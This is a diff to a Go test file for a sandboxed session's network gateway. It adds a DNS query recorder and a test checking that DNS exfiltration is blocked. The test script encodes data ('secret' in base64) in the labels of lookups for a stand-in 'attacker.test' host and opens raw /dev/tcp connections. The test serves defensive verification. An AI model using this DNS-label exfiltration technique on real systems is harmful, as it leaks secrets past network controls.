@@ -9,6 +9,7 @@ import (
 	"os"
 	"strconv"
 	"strings"
+	"sync"
 	"syscall"
 	"testing"
 	"time"
@@ -26,6 +27,31 @@ const fixtureIP = "93.184.216.34"
 
 type fixtures struct {
 	echoPort, closedPort, dnsPort int
+	asked                         *nameLog // every name the fixture resolver was asked for
+}
+
+// nameLog records the names a fixture resolver was asked for, so a test can tell what reached the upstream.
+type nameLog struct {
+	mu    sync.Mutex
+	names []string
+}
+
+func (n *nameLog) add(name string) {
+	n.mu.Lock()
+	n.names = append(n.names, name)
+	n.mu.Unlock()
+}
+
+func (n *nameLog) containing(sub string) []string {
+	n.mu.Lock()
+	defer n.mu.Unlock()
+	var out []string
+	for _, name := range n.names {
+		if strings.Contains(name, sub) {
+			out = append(out, name)
+		}
+	}
+	return out
 }
 
 // startFixtures runs a line-echo TCP server, a port that refuses connections and a DNS server answering
@@ -63,6 +89,7 @@ func startFixtures(t *testing.T) fixtures {
 	}
 	t.Cleanup(func() { pc.Close() })
 	f.dnsPort = pc.LocalAddr().(*net.UDPAddr).Port
+	f.asked = &nameLog{}
 	go func() {
 		buf := make([]byte, 512)
 		for {
@@ -80,7 +107,9 @@ func startFixtures(t *testing.T) fixtures {
 			end := i + 5
 			resp := append([]byte(nil), q[:end]...)
 			binary.BigEndian.PutUint16(resp[2:], 0x8180)
-			ans := map[string][]byte{"api.test": net.ParseIP(fixtureIP).To4(), "internal.test": {10, 1, 2, 3}}[strings.Join(labels, ".")]
+			name := strings.Join(labels, ".")
+			f.asked.add(name)
+			ans := map[string][]byte{"api.test": net.ParseIP(fixtureIP).To4(), "internal.test": {10, 1, 2, 3}}[name]
 			if ans == nil {
 				binary.BigEndian.PutUint16(resp[2:], 0x8183)
 			} else {
@@ -381,5 +410,41 @@ exec 3<>/dev/tcp/` + fixtureIP + `/80 2>/dev/null && echo tcp=connected || echo 
 	}
 	if got := line(out, "tcp"); got != "refused" {
 		t.Errorf("a direct connect at the default level was not refused: %q", out)
+	}
+}
+
+// The exfiltration path, real kernel: a process at the default level encodes data in the labels of queries for names
+// it may not use. Every such query is answered NXDOMAIN by the gateway and none reaches the fixture resolver, while the
+// name the tool set allows still resolves and connects.
+func TestDNSExfiltrationInASession(t *testing.T) {
+	e := newEnv(t)
+	f := startFixtures(t)
+	spec := e.spec(t, "sh")
+	spec.NetTest = f.netTest()
+	spec.Egress = config.EgressConfig{Level: "tool", Allow: []string{"api.test"}}
+	if err := Launch(spec, os.Args[0]); err != nil {
+		t.Skipf("cannot start the session here: %v", err)
+	}
+	t.Cleanup(func() { Stop(e.base, spec.ID) })
+	c, raw, r := dialAttach(t, e, spec.ID, attach.HelloMsg{Mode: attach.ModeExec, Argv: []string{"bash", "-c", `
+for i in $(seq 1 20); do getent hosts "c2VjcmV0-$i.attacker.test" >/dev/null 2>&1 && echo leaked=$i; done
+echo allowed=$(getent hosts api.test | awk '{print $1}')
+exec 3<>/dev/tcp/` + fixtureIP + `/80 && { echo ping >&3; read -t 5 reply <&3; echo tcp=$reply; } || echo tcp=failed
+echo done-exec`}, Term: "xterm", Cols: 200, Rows: 50})
+	if !r.OK {
+		t.Fatalf("exec: %+v", r)
+	}
+	out := readUntil(t, c, raw, "done-exec\r\n")
+	if strings.Contains(out, "leaked=") {
+		t.Errorf("a name outside the tool set resolved: %q", out)
+	}
+	if got := line(out, "allowed"); got != fixtureIP {
+		t.Errorf("the allowed name did not resolve: %q", out)
+	}
+	if got := line(out, "tcp"); got != "echo:ping" {
+		t.Errorf("the allowed name's address did not connect: %q", out)
+	}
+	if leaked := f.asked.containing("attacker"); len(leaked) != 0 {
+		t.Fatalf("the fixture resolver was asked %d queries for a name outside the tool set: %v", len(leaked), leaked[:min(3, len(leaked))])
 	}
 }
